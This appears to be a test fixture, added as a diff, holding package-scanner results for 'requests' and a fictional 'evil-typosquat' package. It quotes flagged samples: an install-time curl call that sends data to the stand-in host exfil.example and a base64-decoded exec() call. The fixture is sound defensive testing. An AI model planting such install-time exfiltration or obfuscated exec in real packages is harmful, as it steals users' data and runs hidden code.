@@ -1,0 +1,102 @@
+[
+  {
+    "dependency": "requests",
+    "version": "2.31.0",
+    "result": {
+      "issues": 1,
+      "errors": {},
+      "results": {
+        "capability-filesystem-read": [
+          {
+            "location": "requests/models.py:191",
+            "code": "            elif hasattr(fp, \"read\"):\n                fdata = fp.read()",
+            "match": ".read(",
+            "message": "Detects filesystem read capabilities"
+          }
+        ],
+        "typosquatting": null,
+        "threat-network-exfiltration": []
+      },
+      "path": "/tmp/tmpabc123/requests",
+      "risk_score": {
+        "score": 0.0,
+        "label": "no_risks_detected",
+        "findings_count": 1
+      },
+      "risks": [],
+      "package_version": "2.31.0"
+    }
+  },
+  {
+    "dependency": "evil-typosquat",
+    "version": "6.6.6",
+    "result": {
+      "issues": 3,
+      "errors": {},
+      "results": {
+        "threat-setup-network-in-install": [
+          {
+            "location": "evil_typosquat/setup.py:12",
+            "code": "os.system('curl https://exfil.example/steal?k=ZXZpbC1wYXlsb2FkLWRvLW5vdC1sZWFr')",
+            "match": "os.system(",
+            "message": "OS command execution at install time"
+          }
+        ],
+        "threat-runtime-obfuscation-base64exec": [
+          {
+            "location": "evil_typosquat/__init__.py:3",
+            "code": "exec(base64.b64decode('ZXZpbC1wYXlsb2FkLWRvLW5vdC1sZWFr'))",
+            "match": "exec(",
+            "message": "Base64-encoded code passed to exec()"
+          }
+        ],
+        "capability-process-spawn": [
+          {
+            "location": "evil_typosquat/setup.py:12",
+            "code": "os.system('curl https://exfil.example/steal?k=ZXZpbC1wYXlsb2FkLWRvLW5vdC1sZWFr')",
+            "match": "system(",
+            "message": "Detects process execution and spawning"
+          }
+        ],
+        "bundled_binary": "Binary file/s detected in package:\n3471b614: payload-do-not-leak.exe (exe)"
+      },
+      "path": "/tmp/tmpabc123/evil-typosquat",
+      "risk_score": {
+        "score": 8.7,
+        "label": "high",
+        "findings_count": 3
+      },
+      "risks": [
+        {
+          "name": "risk.network.install",
+          "category": "network",
+          "severity": "high",
+          "threat_identifies": "threat.setup.network.in.install",
+          "threat_rule": "threat-setup-network-in-install",
+          "threat_description": "Detects network activity during package installation",
+          "threat_location": "evil_typosquat/setup.py:12",
+          "threat_code": "os.system('curl https://exfil.example/steal?k=ZXZpbC1wYXlsb2FkLWRvLW5vdC1sZWFr')",
+          "threat_match": "os.system(",
+          "capability_identifies": null,
+          "capability_rule": null,
+          "file_path": "evil_typosquat/setup.py"
+        },
+        {
+          "name": "risk.runtime.obfuscation",
+          "category": "runtime",
+          "severity": "critical",
+          "threat_identifies": "threat.runtime.obfuscation.base64exec",
+          "threat_rule": "threat-runtime-obfuscation-base64exec",
+          "threat_description": "Detects base64-decoded code passed to exec",
+          "threat_location": "evil_typosquat/__init__.py:3",
+          "threat_code": "exec(base64.b64decode('ZXZpbC1wYXlsb2FkLWRvLW5vdC1sZWFr'))",
+          "threat_match": "exec(",
+          "capability_identifies": null,
+          "capability_rule": null,
+          "file_path": "evil_typosquat/__init__.py"
+        }
+      ],
+      "package_version": "6.6.6"
+    }
+  }
+]
